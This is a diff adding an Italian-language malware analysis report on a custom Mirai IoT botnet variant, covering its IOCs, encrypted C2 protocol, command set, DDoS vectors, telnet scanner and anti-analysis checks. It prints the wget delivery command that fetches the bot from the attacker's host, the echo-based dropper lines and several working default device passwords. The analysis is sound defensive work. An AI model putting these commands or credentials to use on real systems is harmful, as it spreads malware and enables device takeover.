@@ -1,0 +1,63 @@
+# Detailed Reverse Engineering Report — `b741717cf459434a_arm7.elf` (`wowowcow.dns.army`)
+
+## 1. Sommario Esecutivo
+- **Famiglia**: Variante custom avanzata di **Mirai IoT Botnet** (`clang 18.1.6` / `zig-bootstrap` + `musl libc`, statico, stripped)
+- **File**: `b741717cf459434a_arm7.elf` (`275.860 B`, `ELF 32-bit LSB ARM EABI5 hard-float`, non packato UPX)
+- **SHA-256**: `b741717cf459434a4eda585e196036d01d118ca44ac9979d1767e9a9c7cd5842`
+- **Cattura**: `2026-12-05T19:26:18.245Z` su honeypot `telnet` (`root`) da `77.239.124.166`
+- **Comando delivery**: `wget -q http://77.239.124.166:8080/bins/arm7 -O .f`
+- **Pseudo-C Ghidra**: `decompiled/b741717cf459434a_arm7.c` (`170` funzioni esportate)
+
+## 2. Indicatori di Compromissione (IOC)
+| Tipo | Valore | Note |
+|---|---|---|
+| C2 Domain | `wowowcow.dns.army` | Porta TCP `29527` (`0x7357`), risolto via DNS-over-TCP `8.8.8.8:53` (`A` + `TXT`) |
+| C2 / Staging IP | `77.239.124.166` | Fallback IPv4 del C2 (`29527`) + HTTP payload server (`8080`, `GET /bins/%s`) |
+| STUN Server | `stun.l.google.com:19302` | Fallback `74.125.250.129`, usato per rilevare IP pubblico del bot |
+| Execution Marker | `alone in tokyo` | Stringa di conferma / marker |
+| Log / Lock / Spoof | `/var/.lg`, `/var/.%x%x`, `AF_UNIX` abstract lock | Spoofing processo (`argv[0]` + `prctl`): `telnetd`, `udhcpc`, `inetd`, `ntpclient`, `watchdog`, `klogd`, `upnpd`, `dhclient` |
+| Persistenza | `/var/spool/cron/crontabs/root`, `/etc/rc.local`, `/etc/inittab`, `/etc/init.d/rcS`, `/etc/profile.d/rc.sh` | Attivabile via comando C2 `type 11` (`FUN_000482dc`) |
+| Canale Telnet Scanner | `./.f telnet; echo EXECDONE` | `cp /bin/echo .f 2>/dev/null; echo -ne '...'` o `GET /bins/%s HTTP/1.0` |
+
+## 3. Architettura & Cifratura
+1. **Tabella stringhe cifrata (`main` `0x5211c..0x53028`)**:
+   - Alloca 61 slot (`calloc(61, 8)` su `DAT_000867ec`, 56 popolati).
+   - Non usa il classico XOR `0xdeadbeef` di Mirai per le stringhe di config: usa un cifrario custom **S-box 256B tipo RC4 + LFSR 32-bit (`0xd800a4`) + bit-shuffle** (`FUN_00039a00`, `FUN_00039de0`, `FUN_000398c4`, chiave S-box a `0x39dd0`).
+2. **Protocollo C2 cifrato (`0x56edc..0x599bc`)**:
+   - Handshake iniziale con magic `0xcafebabe` (`0x57b78`), seguito da scambio chiave (`FUN_000394c0`) che attiva **ChaCha20** (`FUN_00037a50`, `"expand 32-byte k"`).
+   - Framing (`FUN_00037454`, `FUN_00038110`): header 8 byte `(u8 type, u8 pad_len, u16be len, u32be hash)` + `64..128 B` padding casuale + payload; integrità verificata con hash custom 64-bit (`FUN_000377ac`, seed `0x5fb1232a`).
+
+## 4. Comandi C2 (`0x586f0..0x599bc`)
+- `type 4`: Keepalive / Pong (`c2_send_pkt(..., 4, 0)`)
+- `type 5`: Terminazione pulita (ferma i due killer e termina)
+- `type 6`: `FUN_00038624` — Avvia attacco DDoS (dual-fork watchdog + worker)
+- `type 7`: `FUN_00038460` — Esecuzione comando arbitrario (`<shell> -c <cmd>`)
+- `type 8`: Telemetria host (`uname`, `getcwd`, IP locale, `/proc/meminfo`, `/proc/cpuinfo`, IP pubblico STUN)
+- `type 9`: `FUN_0003905c` / `FUN_0003911c` — **Reverse shell PTY interattiva** (`/dev/ptmx`, `/dev/pts/%d`)
+- `type 10`: `FUN_00038f54` / `FUN_00038c08` — **Proxy / Tunnel TCP** (`select` relay in `FUN_00038930`)
+- `type 11`: `FUN_000482dc` — Installazione persistenza (cron, `inittab`, `rc.local`, `rcS`, `profile.d`)
+
+## 5. Moduli DDoS (`PTR_FUN_00015474`, 14 vettori attivi)
+| ID | Funzione | Vettore |
+|---|---|---|
+| `0` | `FUN_00042e6c` | UDP `SOCK_DGRAM` flood (`udpplain`) |
+| `1` | `FUN_0004467c` | Raw UDP IP flood |
+| `2` | `FUN_0003febc` | Raw TCP SYN flood (header 60B, 20B opzioni TCP) |
+| `3` | `FUN_0003cc58` | Raw TCP ACK flood (`0x1050`) |
+| `4` | `FUN_00040a08` | Raw TCP SYN flood variante (header 64B, 24B opzioni) |
+| `5` | `FUN_0003edd4` | TCP STOMP flood (`connect` + raw `PSH\|ACK` `0x1850`) |
+| `6` | `FUN_0003bda4` | IP-in-IP (`proto 4`) UDP flood |
+| `7` | `FUN_0003a238` | GRE (`proto 0x2f`) IPv4+UDP flood (`greip`) |
+| `8` | `FUN_0003b15c` | Raw ICMP Echo (`type 8`) flood |
+| `9` | `FUN_0003e4c0` | TCP `SOCK_STREAM` non-blocking flood (`1024` socket) |
+| `10` | `FUN_00041564` | Raw TCP SYN flood con profili opzioni TCP OS randomizzati |
+| `11` | `FUN_000454f0` | Valve Source Engine (VSE) UDP flood (`\xff\xff\xff\xffTSource Engine`) |
+| `13` | `FUN_00042160` | Spoofed UDP reflection/amplification flood |
+| `14` | `FUN_0003da60` | Raw TCP ACK flood variante |
+
+## 6. Scanner Telnet, Dropper & Killer
+- **Scanner (`FUN_0004a920`, L13208–17543)**: SYN scan su TCP/23, brute-force con **162 coppie credenziali** (`.rodata 0x15f08..0x16418`, incluse `root:7ujMko0vizxv`, `default:S2fGqNFs`, `admin:Xpon@Olt9417#`, `root:xc3511`), nessun exploit HTTP. Riconosce l'architettura via `/bin/busybox cat /proc/self/exe` (`mips`, `mpsl`, `arm4e`, `arm5e`, `arm7`, `arm64`, `ppc`, `x64`, `x86`).
+- **6 Mini-ELF Dropper embedded**: decifrati con chiave Mirai `0xdeadbeef` (`&DAT_00015eba`) per il caricamento hex-echo (`cp /bin/echo .f`) quando `wget`/`curl` non sono disponibili.
+- **Killer 1 (`FUN_00047b4c`)**: scansiona `/proc/<pid>` ogni `250 ms` (`SIGKILL` a processi `(deleted)`, senza `PT_LOAD`, o in `/tmp/`, `/var/tmp/`, `/root/`, `/dev/shm/`, `/mnt/`).
+- **Killer 2 (`FUN_00048264`)**: termina `wget`, `curl`, `tftp`, `ftp`, `mount`, `chmod`, `socat`, `echo`.
+- **Anti-analysis**: controlla percorsi DMI (`VMware,VirtualBox,KVM,Microsoft,QEMU`) e sniffer (`tcpdump,wireshark,tshark,dumpcap`); imposta `/proc/self/oom_score_adj` a `-1000`.
